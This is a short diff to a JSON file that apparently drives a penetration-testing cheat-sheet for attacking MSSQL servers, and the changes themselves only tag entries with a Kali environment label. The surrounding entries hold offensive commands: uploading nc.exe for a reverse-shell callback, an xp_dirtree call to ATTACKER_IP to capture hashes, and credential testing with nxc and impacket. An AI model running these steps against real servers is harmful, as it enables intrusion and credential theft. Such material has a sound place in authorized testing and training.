@@ -5843,7 +5843,8 @@
      "Check role",
      "1 · Sysadmin",
      "0 · Low privilege"
-    ]
+    ],
+    "env": "kali"
    },
    {
     "cmd": "SELECT SYSTEM_USER AS effective_login, ORIGINAL_LOGIN() AS original_login, IS_SRVROLEMEMBER('sysadmin') AS is_sysadmin;",
@@ -5944,7 +5945,8 @@
     "explanation": "Kali, in a second terminal: listen before starting the callback. Use the current Attacker IP in the SQL command; the target must be able to reach it through your pivot.",
     "section": "OPTIONAL · INTERACTIVE SHELL",
     "route": "1 · Sysadmin",
-    "workflow": true
+    "workflow": true,
+    "env": "kali"
    },
    {
     "cmd": "upload /usr/share/windows-binaries/nc.exe C:\\Users\\Public\\nc.exe",
@@ -6015,7 +6017,8 @@
     "section": "OPTIONAL HASH CAPTURE",
     "route": "0 · Low privilege",
     "fallback": true,
-    "useWhen": "no useful impersonation, linked-server or data lead"
+    "useWhen": "no useful impersonation, linked-server or data lead",
+    "env": "kali"
    },
    {
     "cmd": "xp_dirtree \\\\ATTACKER_IP\\share",
@@ -6028,19 +6031,22 @@
     "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
     "explanation": "Kali: test a known domain credential against this SQL service. Record accepted or refused; do not infer sysadmin from a plain login.",
     "section": "TEST A KNOWN CREDENTIAL",
-    "route": "No login"
+    "route": "No login",
+    "env": "kali"
    },
    {
     "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' --local-auth",
     "explanation": "Kali: use this form only for a SQL-local login. If accepted, select Check role and connect with mssqlclient without -windows-auth.",
     "section": "TEST A SQL LOGIN",
-    "route": "No login"
+    "route": "No login",
+    "env": "kali"
    },
    {
     "cmd": "impacket-mssqlclient '<USER>':'<PASS>'@$IP",
     "explanation": "After a SQL-local login succeeds, connect without -windows-auth. Then choose Check role and run the role query.",
     "section": "CONNECT WITH SQL AUTH",
-    "route": "No login"
+    "route": "No login",
+    "env": "kali"
    }
   ],
   "links": [
@@ -6073,7 +6079,8 @@
    "1 · Sysadmin",
    "0 · Low privilege",
    "No login"
-  ]
+  ],
+  "showKaliBadges": true
  },
  {
   "id": "v6-exp-oracle",
